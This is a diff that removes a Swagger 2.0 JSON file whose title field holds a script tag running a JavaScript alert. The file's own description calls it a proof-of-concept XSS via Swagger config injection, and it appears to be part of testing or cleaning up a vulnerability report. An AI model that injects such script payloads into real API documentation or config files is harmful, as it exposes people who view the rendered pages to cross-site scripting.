@@ -1,9 +1,0 @@
-{
-  "swagger": "2.0",
-  "info": {
-    "title": "<script>alert('XSS_by_m1ghtguy')</script>",
-    "description": "PoC XSS via Swagger config injection",
-    "version": "1.0.0"
-  },
-  "paths": {}
-}
